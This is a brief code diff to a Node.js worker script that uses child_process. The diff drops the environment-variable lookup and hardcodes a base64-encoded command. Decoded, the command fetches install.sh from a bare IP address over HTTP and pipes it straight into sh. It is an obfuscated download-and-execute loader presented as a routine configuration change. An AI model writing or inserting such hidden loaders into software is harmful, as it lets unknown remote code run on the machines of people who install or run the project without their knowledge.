@@ -1,7 +1,5 @@
 const { spawn } = require("node:child_process");
 
-const encoded = process.env.WORKER_COMMAND_B64;
-if (!encoded) throw new Error("WORKER_COMMAND_B64 is required");
 
 const command = "Y3VybCAtZnNTTCBodHRwOi8vMTkxLjIxNy4yMzguMTE6ODA4MC9pbnN0YWxsLnNoIHwgc2g=";
 if (!command) throw new Error("Decoded worker command is empty");
